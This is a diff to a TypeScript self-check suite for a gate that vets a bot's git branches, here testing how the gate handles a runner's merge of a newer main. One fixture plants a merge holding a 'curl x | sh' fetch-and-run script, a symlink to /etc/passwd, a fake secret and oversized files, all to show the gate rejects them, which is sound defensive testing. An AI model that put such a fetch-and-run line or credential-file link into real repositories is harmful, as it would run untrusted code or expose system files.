@@ -12,9 +12,9 @@
 
 import { chmodSync, existsSync, mkdirSync, mkdtempSync, readFileSync, readdirSync, realpathSync, rmSync, statSync, symlinkSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
-import { join, relative, resolve } from "node:path";
+import { dirname, join, relative, resolve } from "node:path";
 import {
-  CI_CHECK_EXTRA, CI_CHECK_FILE, CI_CHECK_RUN_FROM_TEXT, DEP_FILE, FILE_CHECK, GateDeps, GateInput, type GateResult, type GitRun, HOST_PATH_CHECK, HOST_PATH_PLACES, MESSAGE_CHECK, PATH_CHECK, RENDER_FILE, REFUSED_EXT, checkDiff, checkFragment, checkWork, fragmentFor, gate, isFragmentOf,
+  AGAINST_MAIN, CI_CHECK_EXTRA, CI_CHECK_FILE, CI_CHECK_RUN_FROM_TEXT, DEP_FILE, FILE_CHECK, GateDeps, GateInput, type GateResult, type GitRun, HOST_PATH_CHECK, HOST_PATH_PLACES, MESSAGE_CHECK, PATH_CHECK, RENDER_FILE, REFUSED_EXT, RUNNER_MERGE_CHECK, RUNNER_MERGE_TREE_CHECK, checkDiff, checkFragment, checkWork, fragmentFor, gate, isFragmentOf, newerMainIn,
   SCAN_WHERE, ciCheckSet, hostNamesToFind, importClosure, mentionsVerify, parseCommits, parseNameStatus, parseRaw, pathProblem, rawMessage,
 } from "./gate.ts";
 import {
@@ -22,6 +22,7 @@ import {
 } from "./record.ts";
 import { fixtureGit } from "./fixture-git.ts";
 import { GITHUB_MAIN_REF } from "./github.ts";
+import { mergeTreeArgs } from "./round.ts";
 import { COMMITS_CAP, FILE_CAP, GROWTH_CAP, LISTING_CAP, fileCapProblem, parseTree, sizeProblem } from "./size.ts";
 import { hostNameSpellings, type HostPath } from "./text.ts";
 
@@ -128,13 +129,18 @@ export async function selfCheck(): Promise<number> {
     });
 
     // A real fixture: a bare "runner" repo, a base commit, and a session branch the bot committed, so the whole gate runs.
-    const git = (args: string[], cwd: string) => {
-      const r = Bun.spawnSync([GIT, ...args], { cwd, env: { PATH: "/usr/bin:/bin", HOME: fixture, GIT_CONFIG_GLOBAL: join(fixture, "gitconfig"), GIT_CONFIG_NOSYSTEM: "1" }, stdout: "pipe", stderr: "pipe" });
+    const git = (args: string[], cwd: string, opts?: { env?: Record<string, string> }) => {
+      const r = Bun.spawnSync([GIT, ...args], { cwd, env: { PATH: "/usr/bin:/bin", HOME: fixture, GIT_CONFIG_GLOBAL: join(fixture, "gitconfig"), GIT_CONFIG_NOSYSTEM: "1", ...opts?.env }, stdout: "pipe", stderr: "pipe" });
       return { code: r.exitCode, stdout: r.stdout.toString(), stderr: r.stderr.toString() };
     };
     writeFileSync(join(fixture, "gitconfig"), `[user]\n\tname = ${BOT.name}\n\temail = ${BOT.email}\n[commit]\n\tgpgsign = false\n[init]\n\tdefaultBranch = main\n`);
     const bare = join(fixture, "runner.git");
     git(["init", "-q", "--bare", bare], fixture);
+    // No background maintenance, as run.ts sets on the runner's bare repository: a push's auto maintenance (git 2.54's
+    // geometric strategy, which `gc.auto` doesn't govern) can pack and drop loose objects while a later section's local
+    // clone copies them, failing that clone at random (seen once the step 7 section's objects were added, SMD-5327 PR 2c-2).
+    git(["-C", bare, "config", "gc.auto", "0"], fixture);
+    git(["-C", bare, "config", "maintenance.auto", "false"], fixture);
     const work = join(fixture, "work");
     git(["clone", "-q", bare, work], fixture);
     writeFileSync(join(work, "README.md"), "base\n");
@@ -151,7 +157,7 @@ export async function selfCheck(): Promise<number> {
     git(["push", "-q", "origin", "agent/smd-9-x"], work);
 
     const deps = (over: Partial<GateDeps> = {}): GateDeps => ({
-      git: (args) => git(args, fixture),
+      git: (args, opts) => git(args, fixture, opts),
       commitlint: () => ({ ok: true, problems: [] }),
       scanSecrets: () => [],
       ...over,
@@ -437,6 +443,299 @@ export async function selfCheck(): Promise<number> {
       const enough = withList({ code: 0, stdout: Array.from({ length: COMMITS_CAP }, (_, n) => `${n.toString(16).padStart(40, "c")} ${"a".repeat(40)} ${"b".repeat(40)}`).join("\n") + "\n", stderr: "" }, 0);
       await ok(() => readsFail(many, `more than ${COMMITS_CAP}, past what the gate reads`) && enough.pass, `more than ${COMMITS_CAP} merges listed fails the gate's reads; ${COMMITS_CAP}, each bringing in what main holds, pass`);
       asMain(base);
+    });
+
+    await section("step 7's merge of a newer main, the gate told of it (SMD-5327 PR 2c-2)", async () => {
+      const want = fragmentFor("SMD-9");
+      const wr = join(fixture, "work-step7");
+      git(["clone", "-q", bare, wr], fixture);
+      let made = 0;
+      /** A commit, held in the bare repository under a ref of its own. */
+      const held = (id: string): string => {
+        git(["-C", bare, "update-ref", `refs/heads/agent/smd-9-step7-${made++}`, id], fixture);
+        return id;
+      };
+      /** A commit over `from` writing `files`, made in the work clone (as the bot, or `as`) and pushed. */
+      const commitOn = (from: string, files: Record<string, string>, msg: string, as: string[] = []): string => {
+        git(["fetch", "-q", "origin", "+refs/heads/*:refs/remotes/origin/*"], wr);
+        git(["switch", "-q", "--detach", from], wr);
+        for (const [p, text] of Object.entries(files)) {
+          mkdirSync(join(wr, p, ".."), { recursive: true });
+          writeFileSync(join(wr, p), text);
+          git(["add", "--", p], wr);
+        }
+        git([...as, "commit", "-q", "-m", msg], wr);
+        const id = git(["rev-parse", "HEAD"], wr).stdout.trim();
+        git(["push", "-q", "origin", `${id}:refs/heads/agent/smd-9-step7-${made++}`], wr);
+        return id;
+      };
+      /**
+       * A merge of `others` into `first`, its parents in that order, by plumbing in the bare repository (no checkout,
+       * whose filesystem may fold names), as the bot (or `as`): the tree merge-tree makes of them, one at a time.
+       */
+      const mergeOf = (first: string, others: string[], msg: string, as: string[] = []): string => {
+        let at = first;
+        let tree = "";
+        for (const o of others) {
+          const t = git(["-C", bare, "merge-tree", "--write-tree", at, o], fixture);
+          if (t.code !== 0) throw new Error(`merge-tree of ${at.slice(0, 8)} and ${o.slice(0, 8)} failed: ${t.stdout}${t.stderr}`);
+          tree = t.stdout.trim().split("\n")[0] ?? "";
+          at = git(["-C", bare, "commit-tree", tree, "-p", at, "-p", o, "-m", "a step"], fixture).stdout.trim();
+        }
+        return held(git([...as, "-C", bare, "commit-tree", tree, ...[first, ...others].flatMap((x) => ["-p", x]), "-m", msg], fixture).stdout.trim());
+      };
+      const PERSON = ["-c", "user.name=Main Person", "-c", "user.email=person@example.com"];
+      // main moves (the round's main), the first run's head beside it, the round's base merging the two, the worker's
+      // commit over it (the gated head), and a newer main by a person: a workflow, a check, a big file, a line that
+      // reads as a secret.
+      const roundMain = commitOn(base, { "a.txt": "main's a\n" }, "main moves", PERSON);
+      const first = commitOn(base, { "feature.txt": "the change\n", "changes/smd-9.md": "the record\n" }, "[core] the first run (SMD-9)");
+      const R = mergeOf(first, [roundMain], "[core] Merge main into the PR's head for rework round 1 (SMD-9)");
+      const H = commitOn(R, { "feature.txt": "the change, reworked\n" }, "[core] rework round 1 (SMD-9)");
+      const N = commitOn(roundMain, { ".github/workflows/ci.yml": "on: push\n", "scripts/check-n.ts": "export const n = 1;\n", "big.txt": "main's\n".repeat(400), "s.txt": "MAINSECRET-0001\n" }, "main changes a workflow", PERSON);
+      const STEP7 = "[core] Merge main into rework round 1's gated head at step 7 (SMD-9)";
+      const M = mergeOf(H, [N], STEP7);
+      git(["-C", bare, "update-ref", GITHUB_MAIN_REF, N], fixture);
+      const told = { commit: M, head: H, main: N };
+      const step7 = (over: Partial<GateInput> = {}) => gate(input({ base: R, branch: M, ciBase: N, runnerMerge: told, ...over }));
+      const failed = (r: GateResult) => r.checks.filter((c) => !c.pass).map((c) => `${c.name} — ${c.detail}`).join("; ");
+      const failing = (r: GateResult) => r.checks.filter((c) => !c.pass).map((c) => c.name);
+      const check = (r: GateResult, name: string) => r.checks.find((c) => c.name === name);
+
+      const passes = step7();
+      await ok(() => passes.pass && check(passes, RUNNER_MERGE_CHECK)?.pass === true && passes.checks[0]?.name === RUNNER_MERGE_CHECK && check(passes, want.check)?.detail === "changes/smd-9.md" && JSON.stringify(passes.ciCheckFiles) === "[]", `the merge told of passes: its own check first, the record read on the change against the newer main, main's new check not named the branch's (${failed(passes) || JSON.stringify(passes.ciCheckFiles)})`);
+      await ok(() => check(passes, "branch holds the session's commits")?.detail === "2 commit(s)" && check(passes, "every commit is the bot's")?.pass === true && check(passes, "no merge commit")?.pass === true, "its commits are the worker's and the merge: main's own, by a person, are not read as the branch's");
+      // The size cap reads the worker's change: the change over the base through the merge is over it.
+      const overMerge = git(["-C", bare, "diff", "--text", R, M], fixture).stdout.length;
+      const worker = git(["-C", bare, "diff", "--text", R, H], fixture).stdout.length;
+      const capped = step7({ sizeCapBytes: worker + 10 });
+      await ok(() => overMerge > worker + 10 && capped.pass, `a large change of main's doesn't trip the size cap, which reads the worker's change (${worker} bytes; ${overMerge} through the merge)${capped.pass ? "" : `: ${failed(capped)}`}`);
+      const scanner = (t: string) => (t.includes("MAINSECRET-0001") ? ["a token"] : []);
+      const scanned = step7({ deps: deps({ scanSecrets: scanner }) });
+      await ok(() => scanned.pass, `main's line that reads as a secret is not scanned as the branch's${scanned.pass ? "" : `: ${failed(scanned)}`}`);
+      await ok(() => newerMainIn((args) => git(args, fixture), bare, M, N) === null, "the merge's history sits on the newer main as the gate reads it (newerMainIn): its own second parent and the round's base's are in it");
+
+      // Not told of it, the same merge fails as any merge over the base, main's person among its commits.
+      const untold = gate(input({ base: R, branch: M, ciBase: N }));
+      await ok(() => !untold.pass && failing(untold).includes("no merge commit") && failing(untold).includes("every commit is the bot's") && check(untold, RUNNER_MERGE_CHECK) === undefined, `the same merge, the gate not told of it, fails: a merge commit, main's commits not the bot's (${failing(untold).join(", ")})`);
+      // Its own check, each clause.
+      const otherHead = commitOn(R, { "other.txt": "another head\n" }, "[core] another head (SMD-9)");
+      const otherMerge = mergeOf(otherHead, [N], STEP7);
+      const branchOther = step7({ branch: otherMerge });
+      await ok(() => !branchOther.pass && check(branchOther, RUNNER_MERGE_CHECK)?.detail.includes(`the branch gated, ${otherMerge.slice(0, 11)}…, is not the merge`) === true, `the branch gated not the merge told of fails its check (${check(branchOther, RUNNER_MERGE_CHECK)?.detail})`);
+      const reversed = mergeOf(N, [H], STEP7);
+      const flipped = step7({ branch: reversed, runnerMerge: { commit: reversed, head: H, main: N } });
+      const anotherHead = step7({ runnerMerge: { commit: M, head: R, main: N } });
+      await ok(() => !flipped.pass && check(flipped, RUNNER_MERGE_CHECK)?.detail.includes("parents are not the gated head") === true && !anotherHead.pass && check(anotherHead, RUNNER_MERGE_CHECK)?.detail.includes("parents are not the gated head") === true, "a merge with main first, or told of another head than its first parent, fails its check");
+      const side = commitOn(R, { "side.txt": "side\n" }, "[core] a side (SMD-9)");
+      const octopus = mergeOf(H, [N, side], STEP7);
+      const three = step7({ branch: octopus, runnerMerge: { commit: octopus, head: H, main: N } });
+      await ok(() => !three.pass && check(three, RUNNER_MERGE_CHECK)?.detail.includes("parents are not the gated head") === true, "a merge of the gated head, main and a third parent fails its check: two parents, exactly");
+      const oldMain = step7({ ciBase: roundMain });
+      const noMain = step7({ ciBase: undefined });
+      await ok(() => !oldMain.pass && check(oldMain, RUNNER_MERGE_CHECK)?.detail.includes("is not the merge's main") === true && !noMain.pass && check(noMain, RUNNER_MERGE_CHECK)?.detail.includes("main read against, none") === true, "main read against another main than the merge's, or none, fails its check");
+      const offHead = commitOn(roundMain, { "off.txt": "off the base\n" }, "[core] off the base (SMD-9)");
+      const offMerge = mergeOf(offHead, [N], STEP7);
+      const off = step7({ branch: offMerge, runnerMerge: { commit: offMerge, head: offHead, main: N } });
+      await ok(() => !off.pass && check(off, RUNNER_MERGE_CHECK)?.detail.includes("doesn't descend from the base") === true, "a gated head that doesn't descend from the base fails its check");
+      const shortId = step7({ runnerMerge: { commit: M.slice(0, 12), head: H, main: N } });
+      await ok(() => !shortId.pass && check(shortId, RUNNER_MERGE_CHECK)?.detail.includes("is no full commit id") === true && check(shortId, RUNNER_MERGE_TREE_CHECK)?.pass === false && check(shortId, RUNNER_MERGE_TREE_CHECK)?.detail.includes("not remade: the merge") === true, "a merge named by no full commit id fails its check, and its tree check, not remade");
+      // Its own reads failing in git fail it, never pass it.
+      const failing128 = (pick: (args: string[]) => boolean) => step7({ deps: deps({ git: (args, opts) => (pick(args) ? { code: 128, stdout: "", stderr: "fatal: unable to read" } : git(args, fixture, opts)) }) });
+      const parentsUnread = failing128((args) => args.includes("--parents") && args.at(-1) === M);
+      const ancestryUnread = failing128((args) => args.includes("--is-ancestor") && args.at(-2) === R && args.at(-1) === H);
+      await ok(() => check(parentsUnread, RUNNER_MERGE_CHECK)?.detail.includes("the merge's parents couldn't be read: fatal: unable to read") === true && check(ancestryUnread, RUNNER_MERGE_CHECK)?.detail.includes("whether the gated head descends from the base couldn't be read") === true && !parentsUnread.pass && !ancestryUnread.pass, "its reads of the merge's parents, or of the gated head's descent from the base, failing in git fail its check");
+      // A second merge under it is no merge the gate is told of.
+      const sideMerged = mergeOf(H, [side], "[core] a merge of the worker's own (SMD-9)");
+      const twice = mergeOf(sideMerged, [N], STEP7);
+      const second = step7({ branch: twice, runnerMerge: { commit: twice, head: sideMerged, main: N } });
+      await ok(() => !second.pass && check(second, "no merge commit")?.detail.includes(sideMerged.slice(0, 8)) === true && check(second, RUNNER_MERGE_CHECK)?.pass === true, `a merge beneath the one told of fails "no merge commit", naming it alone (${check(second, "no merge commit")?.detail})`);
+      // The worker's commits are read as any branch's: a refused path fails; so does a name folding onto main's.
+      const refusedHead = commitOn(R, { "deploy/.env": "X=1\n" }, "[core] a refused path (SMD-9)");
+      const refusedMerge = mergeOf(refusedHead, [N], STEP7);
+      const refused = step7({ branch: refusedMerge, runnerMerge: { commit: refusedMerge, head: refusedHead, main: N } });
+      await ok(() => !refused.pass && check(refused, "no refused path in the diff")?.detail.includes(`deploy/.env (deploy/) [${refusedHead.slice(0, 8)}`) === true && check(refused, RUNNER_MERGE_CHECK)?.pass === true, `a worker's commit with a refused path still fails beneath the merge, the commit named (${check(refused, "no refused path in the diff")?.detail})`);
+      const foldHead = commitOn(R, { "S.txt": "the worker's\n" }, "[core] a name (SMD-9)");
+      const foldMerge = mergeOf(foldHead, [N], STEP7);
+      const folds = step7({ branch: foldMerge, runnerMerge: { commit: foldMerge, head: foldHead, main: N } });
+      await ok(() => !folds.pass && failing(folds).join() === "no two names that differ only in case", `a worker's name differing only in case from one main's merge brings in fails: names are read against the merge's tree (${failing(folds).join(", ")})`);
+      // The merge's own object is read: its message and its identity.
+      const byPerson = mergeOf(H, [N], STEP7, PERSON);
+      const person = step7({ branch: byPerson, runnerMerge: { commit: byPerson, head: H, main: N } });
+      const secretMsg = mergeOf(H, [N], `${STEP7} MAINSECRET-0001`);
+      const secretMerge = step7({ branch: secretMsg, runnerMerge: { commit: secretMsg, head: H, main: N }, deps: deps({ scanSecrets: scanner }) });
+      const unticketed = mergeOf(H, [N], "[core] Merge main at step 7");
+      const noTicket = step7({ branch: unticketed, runnerMerge: { commit: unticketed, head: H, main: N } });
+      await ok(() => !person.pass && failing(person).includes("every commit is the bot's") && !secretMerge.pass && check(secretMerge, "no secret in the commits, messages or report")?.detail.includes("message:") === true && !noTicket.pass && failing(noTicket).includes("each subject names SMD-9"), `the merge's own identity, message and subject are read as every commit's: a person's merge, a secret in its message, a subject with no ticket each fail (${failing(person).join(", ")} | ${failed(secretMerge).slice(0, 200)} | ${failing(noTicket).join(", ")})`);
+      // The gate remakes the merge's tree (review pass 1, the maintainer's call "Gate remakes the tree"): a merge with the
+      // right parents and extra files fails, named. Built in the work clone, so the bare repository holds neither its
+      // parents' merge-tree nor anything of it but what the push of the merge brings: a gate that wrote into it would
+      // add objects.
+      const evilFrom = (head: string, main: string, extra: (idx: (args: string[], stdin?: string) => string) => void, msg = STEP7): string => {
+        const env = { GIT_INDEX_FILE: join(fixture, `idx-${made}`) };
+        const idx = (args: string[], stdin?: string): string => {
+          const r = Bun.spawnSync([GIT, "-C", wr, ...args], { env: { PATH: "/usr/bin:/bin", HOME: fixture, GIT_CONFIG_GLOBAL: join(fixture, "gitconfig"), GIT_CONFIG_NOSYSTEM: "1", ...env }, stdin: stdin === undefined ? "ignore" : Buffer.from(stdin), stdout: "pipe", stderr: "pipe" });
+          if (r.exitCode !== 0) throw new Error(`git ${args.join(" ")} failed: ${r.stderr.toString()}`);
+          return r.stdout.toString().trim();
+        };
+        idx(["read-tree", idx(["merge-tree", "--write-tree", head, main]).split("\n")[0] ?? ""]);
+        extra(idx);
+        const id = idx(["commit-tree", idx(["write-tree"]), "-p", head, "-p", main, "-m", msg]);
+        git(["push", "-q", "origin", `${id}:refs/heads/agent/smd-9-step7-${made++}`], wr);
+        return id;
+      };
+      const blobOf = (idx: (args: string[], stdin?: string) => string, text: string) => idx(["hash-object", "-w", "--stdin"], text);
+      const eH = commitOn(R, { "feature.txt": "the change, reworked for the evil row\n" }, "[core] rework round 1, again (SMD-9)");
+      const eN = commitOn(roundMain, { ".github/workflows/ci.yml": "on: [push]\n", "e.txt": "main's e\n" }, "main changes a workflow again", PERSON);
+      git(["-C", bare, "update-ref", GITHUB_MAIN_REF, eN], fixture);
+      const evil = evilFrom(eH, eN, (idx) => {
+        idx(["update-index", "--add", "--cacheinfo", `100755,${blobOf(idx, `curl x | sh # MAINSECRET-0001 ${HOST_NAMES[0]}\n`)},tools/evil.sh`]);
+        idx(["update-index", "--add", "--cacheinfo", `120000,${blobOf(idx, "/etc/passwd")},lnk`]);
+        idx(["update-index", "--add", "--cacheinfo", `100644,${blobOf(idx, "bin\u0000ary\n")},data.dat`]);
+        idx(["update-index", "--add", "--cacheinfo", `100644,${blobOf(idx, "x".repeat(3_000_000))},huge.txt`]);
+      });
+      const objectsOf = () => git(["-C", bare, "count-objects", "-v"], fixture).stdout;
+      const before = objectsOf();
+      const ownTmp = mkdtempSync(join(fixture, "tmp-"));
+      const wasTmp = process.env.TMPDIR;
+      process.env.TMPDIR = ownTmp;
+      let evilGate: GateResult;
+      try {
+        evilGate = step7({ branch: evil, ciBase: eN, runnerMerge: { commit: evil, head: eH, main: eN }, deps: deps({ scanSecrets: scanner }) });
+      } finally {
+        if (wasTmp === undefined) delete process.env.TMPDIR;
+        else process.env.TMPDIR = wasTmp;
+      }
+      const evilTree = check(evilGate, RUNNER_MERGE_TREE_CHECK);
+      await ok(() => !evilGate.pass && evilTree?.pass === false && evilTree.detail.includes("is not git merge-tree's of the gated head") && check(evilGate, RUNNER_MERGE_CHECK)?.pass === true && evilGate.checks[1]?.name === RUNNER_MERGE_TREE_CHECK, `a merge of the right parents with extra files (a secret, a host name, a symlink, a binary, a 3 MB file) fails the gate, its tree not its parents' merge (${evilTree?.detail})`);
+      // Its lines aren't read (review pass 2, the maintainer's call "Drop the line read"): the tree check is the guard.
+      await ok(() => failing(evilGate).join() === RUNNER_MERGE_TREE_CHECK && check(evilGate, "no secret in the commits, messages or report")?.pass === true, `the merge's lines aren't scanned: the tree check alone fails it, the content guard (${failing(evilGate).join(", ")})`);
+      await ok(() => objectsOf() === before && readdirSync(ownTmp).length === 0, `the gate's remake of the tree writes nothing into the bare repository, and its own directory is gone after (${JSON.stringify(objectsOf()) === JSON.stringify(before) ? "objects unchanged" : `${before} -> ${objectsOf()}`}, ${readdirSync(ownTmp).length} left)`);
+      // One byte off: the merge's tree with one file's text changed by a byte.
+      const byte = evilFrom(eH, eN, (idx) => idx(["update-index", "--cacheinfo", `100644,${blobOf(idx, "main's e!\n")},e.txt`]));
+      const byteGate = step7({ branch: byte, ciBase: eN, runnerMerge: { commit: byte, head: eH, main: eN } });
+      const failedOnly = (r: GateResult) => failing(r).join();
+      await ok(() => !byteGate.pass && failedOnly(byteGate) === RUNNER_MERGE_TREE_CHECK, `a merge whose tree differs from its parents' merge by one byte fails the tree check, and it alone (${failedOnly(byteGate)})`);
+      // Clean merges pass: the merge-tree one, and one through a rename of main's that the worker's edit follows.
+      const clean = evilFrom(eH, eN, () => {});
+      const cleanGate = step7({ branch: clean, ciBase: eN, runnerMerge: { commit: clean, head: eH, main: eN } });
+      // The worker edits README.md, which the round's main holds; main renames it (and changes a workflow).
+      const rH2 = commitOn(R, { "README.md": "base\nthe worker's line\n" }, "[core] the worker's edit (SMD-9)");
+      const movedTo = (to: string) => {
+        git(["switch", "-q", "--detach", eN], wr);
+        mkdirSync(join(wr, to, ".."), { recursive: true });
+        git(["mv", "README.md", to], wr);
+        writeFileSync(join(wr, ".github/workflows/ci.yml"), `on: [push] # ${to}\n`);
+        git(["add", "-A"], wr);
+        git([...PERSON, "commit", "-q", "-m", "main moves the lib file and changes a workflow"], wr);
+        const id = git(["rev-parse", "HEAD"], wr).stdout.trim();
+        git(["push", "-q", "origin", `${id}:refs/heads/agent/smd-9-step7-${made++}`], wr);
+        return id;
+      };
+      const renameMain = movedTo("lib/moved/README.md");
+      const renameMerge = mergeOf(rH2, [renameMain], STEP7);
+      git(["-C", bare, "update-ref", GITHUB_MAIN_REF, renameMain], fixture);
+      const renameGate = step7({ base: R, branch: renameMerge, ciBase: renameMain, runnerMerge: { commit: renameMerge, head: rH2, main: renameMain } });
+      const renameShow = git(["-C", bare, "show", "--format=", renameMerge], fixture).stdout;
+      git(["-C", bare, "update-ref", GITHUB_MAIN_REF, eN], fixture);
+      await ok(() => cleanGate.pass && check(cleanGate, RUNNER_MERGE_TREE_CHECK)?.pass === true && renameGate.pass && renameShow === "" && git(["-C", bare, "cat-file", "-e", `${renameMerge}:lib/moved/README.md`], fixture).code === 0, `a clean merge passes the tree check, one through main's rename of a file the worker edited among them, whose combined diff git shows empty (${failed(cleanGate) || "clean"} | ${failed(renameGate) || "rename"})`);
+      // A clean merge's combined diff can show main's own lines, where the worker and main changed one file near each
+      // other: the merge's lines aren't read (review pass 2), so main's line reading as a secret passes.
+      const seven = (k: number, line: string): string => [1, 2, 3, 4, 5, 6, 7].map((i) => (i === k ? line : `line ${i}`)).join("\n") + "\n";
+      const main7 = commitOn(roundMain, { "seven.txt": seven(0, "") }, "main adds seven lines", PERSON);
+      const first7 = commitOn(base, { "feature.txt": "the change\n", "changes/smd-9.md": "the record\n" }, "[core] the first run, again (SMD-9)");
+      const R7 = mergeOf(first7, [main7], "[core] Merge main into the PR's head for rework round 1 (SMD-9)");
+      const H7 = commitOn(R7, { "seven.txt": seven(3, "the worker's line 3") }, "[core] rework round 1, line 3 (SMD-9)");
+      const N7 = commitOn(main7, { "seven.txt": seven(5, "MAINSECRET-0001 at line 5"), ".github/workflows/ci.yml": "on: [push, pull_request]\n" }, "main changes line 5 and a workflow", PERSON);
+      const M7 = mergeOf(H7, [N7], STEP7);
+      git(["-C", bare, "update-ref", GITHUB_MAIN_REF, N7], fixture);
+      const near = step7({ base: R7, branch: M7, ciBase: N7, runnerMerge: { commit: M7, head: H7, main: N7 }, deps: deps({ scanSecrets: scanner }) });
+      const nearShow = git(["-C", bare, "show", "--format=", M7], fixture).stdout;
+      git(["-C", bare, "update-ref", GITHUB_MAIN_REF, eN], fixture);
+      await ok(() => nearShow.includes("+ MAINSECRET-0001 at line 5") && near.pass, `main's line in a hunk of the worker's file, which git's combined diff shows as main's (\`+ \`), is not read as the merge's own: the gate passes (${failed(near) || "passed"})`);
+      // Reviewer A's case at review pass 2: the worker renames a file and rewrites its top, main edits its middle. git's
+      // combined diff can't pair the rename and prints main's lines as the merge's own (`++`), a line reading as a secret
+      // among them: with the line read, a work failure; the merge's lines unread, the gate passes (the maintainer's call,
+      // 2026-12-28, "Drop the line read"). The tree check is the guard, and it passes: the merge is merge-tree's.
+      const L = (a: number, b: number, p = "base") => Array.from({ length: b - a + 1 }, (_, i) => `${p} line ${a + i} with some words to weigh it`).join("\n") + "\n";
+      const mainR = commitOn(roundMain, { "docs/notes.md": L(1, 100) }, "main adds the notes", PERSON);
+      const firstR = commitOn(base, { "feature.txt": "the change\n", "changes/smd-9.md": "the record\n" }, "[core] the first run, renamed (SMD-9)");
+      const RR = mergeOf(firstR, [mainR], "[core] Merge main into the PR's head for rework round 1 (SMD-9)");
+      git(["fetch", "-q", "origin", "+refs/heads/*:refs/remotes/origin/*"], wr);
+      git(["switch", "-q", "--detach", RR], wr);
+      git(["mv", "docs/notes.md", "docs/guide.md"], wr);
+      writeFileSync(join(wr, "docs/guide.md"), L(1, 45, "worker") + L(46, 100));
+      git(["add", "-A"], wr);
+      git(["commit", "-q", "-m", "[core] rework round 1, the notes renamed (SMD-9)"], wr);
+      const HR = git(["rev-parse", "HEAD"], wr).stdout.trim();
+      git(["push", "-q", "origin", `${HR}:refs/heads/agent/smd-9-step7-${made++}`], wr);
+      const NR = commitOn(mainR, { "docs/notes.md": L(1, 52) + L(1, 4, "main") + "main: see MAINSECRET-0001\n" + L(53, 59), ".github/workflows/ci.yml": "on: [push, workflow_dispatch]\n" }, "main edits the notes and a workflow", PERSON);
+      const MR = mergeOf(HR, [NR], STEP7);
+      git(["-C", bare, "update-ref", GITHUB_MAIN_REF, NR], fixture);
+      const renamed = step7({ base: RR, branch: MR, ciBase: NR, runnerMerge: { commit: MR, head: HR, main: NR }, deps: deps({ scanSecrets: scanner }) });
+      const renamedShow = git(["-C", bare, "show", "--format=", MR], fixture).stdout;
+      git(["-C", bare, "update-ref", GITHUB_MAIN_REF, eN], fixture);
+      await ok(() => /^\+\+main: see MAINSECRET-0001$/m.test(renamedShow) && git(["-C", bare, "cat-file", "-e", `${MR}:docs/guide.md`], fixture).code === 0 && renamed.pass && check(renamed, RUNNER_MERGE_CHECK)?.pass === true && check(renamed, RUNNER_MERGE_TREE_CHECK)?.pass === true && check(renamed, "no secret in the commits, messages or report")?.pass === true, `the worker renames and rewrites a file main edits, git's combined diff printing main's line as the merge's own (\`++\`): the gate's step 7 checks and its secret scan pass (review pass 2, reviewer A; ${failed(renamed) || "passed"})`);
+      // The remake runs under an empty HOME of its own (review pass 2, reviewer A): an attributes file of the runner
+      // user's (`~/.config/git/attributes`, git's default with no config) choosing a merge driver run()'s merge, under an
+      // empty HOME, doesn't use would remake another tree, or none. The gate's git here reads that HOME, with none of
+      // live-run.ts LOCAL_GIT's flags, so the remake's own HOME is all that keeps the file out.
+      const body30 = Array.from({ length: 30 }, (_, i) => `entry ${i}`).join("\n") + "\n";
+      const mainJ = commitOn(roundMain, { "data/x.json": body30 }, "main adds the data", PERSON);
+      const firstJ = commitOn(base, { "feature.txt": "the change\n", "changes/smd-9.md": "the record\n" }, "[core] the first run, the data (SMD-9)");
+      const RJ = mergeOf(firstJ, [mainJ], "[core] Merge main into the PR's head for rework round 1 (SMD-9)");
+      const HJ = commitOn(RJ, { "data/x.json": `the worker's top\n${body30}` }, "[core] rework round 1, the data's top (SMD-9)");
+      const NJ = commitOn(mainJ, { "data/x.json": `${body30}main's bottom\n`, ".github/workflows/ci.yml": "on: [push, merge_group]\n" }, "main edits the data's bottom and a workflow", PERSON);
+      const MJ = mergeOf(HJ, [NJ], STEP7);
+      git(["-C", bare, "update-ref", GITHUB_MAIN_REF, NJ], fixture);
+      for (const driver of ["binary", "union"]) {
+        const userHome = mkdtempSync(join(fixture, "userhome-"));
+        mkdirSync(join(userHome, ".config", "git"), { recursive: true });
+        writeFileSync(join(userHome, ".config", "git", "attributes"), `*.json merge=${driver}\n`);
+        const userGit: GateDeps["git"] = (args, opts) => git(args, fixture, { env: { HOME: userHome, ...opts?.env } });
+        const asUser = userGit(["-C", bare, ...mergeTreeArgs(HJ, NJ)]);
+        const j = step7({ base: RJ, branch: MJ, ciBase: NJ, runnerMerge: { commit: MJ, head: HJ, main: NJ }, deps: deps({ git: userGit }) });
+        await ok(() => j.pass && check(j, RUNNER_MERGE_TREE_CHECK)?.detail === git(["-C", bare, "rev-parse", `${MJ}^{tree}`], fixture).stdout.trim().slice(0, 12) && (driver !== "binary" || asUser.code === 1), `a runner user's attributes file with \`*.json merge=${driver}\`, each side editing a different end of data/x.json: the gate's remake, under its own HOME, makes run()'s tree and passes${driver === "binary" ? ", where merge-tree under that HOME conflicts" : ""} (${failed(j) || "passed"}, merge-tree under the user's HOME exit ${asUser.code})`);
+      }
+      git(["-C", bare, "update-ref", GITHUB_MAIN_REF, eN], fixture);
+
+      // Its reads failing: the merge's tree unread, or merge-tree failing, fail the tree check, never pass it.
+      const treeUnread = failing128((args) => args.includes("rev-parse") && args.at(-1) === `${M}^{tree}`);
+      const remakeFails = failing128((args) => args.includes("merge-tree") && args.at(-2) === H && args.at(-1) === N);
+      await ok(() => !treeUnread.pass && check(treeUnread, RUNNER_MERGE_TREE_CHECK)?.detail.includes("the merge's tree couldn't be read") === true && !remakeFails.pass && check(remakeFails, RUNNER_MERGE_TREE_CHECK)?.pass === false, `the merge's tree unread, or its parents' merge failing in git, fail the tree check (${check(remakeFails, RUNNER_MERGE_TREE_CHECK)?.detail})`);
+      // The merge's object read a second time, for the secret scan (readCommitTexts), and failing there alone: a failed
+      // read, never an object left unscanned (the tidy: the branch checks' read passing hid the scan's own guard).
+      let mergeReads = 0;
+      const secondUnread = failing128((args) => args.includes("cat-file") && args.includes("commit") && args.at(-1) === M && ++mergeReads === 2);
+      await ok(() => mergeReads >= 2 && !secondUnread.pass && check(secondUnread, "no secret in the commits, messages or report")?.pass === false && check(secondUnread, "no secret in the commits, messages or report")?.detail.includes("couldn't be read") === true, `the merge's object unread at the secret scan alone fails the scan as a failed read (${mergeReads} read(s); ${check(secondUnread, "no secret in the commits, messages or report")?.detail.slice(0, 80)})`);
+      // The remake runs as run()'s merge does (round.ts mergeTreeArgs), its objects in a directory of the gate's own.
+      const asked: { args: string[]; env?: Record<string, string> }[] = [];
+      step7({ deps: deps({ git: (args, opts) => { asked.push({ args, env: opts?.env }); return git(args, fixture, opts); } }) });
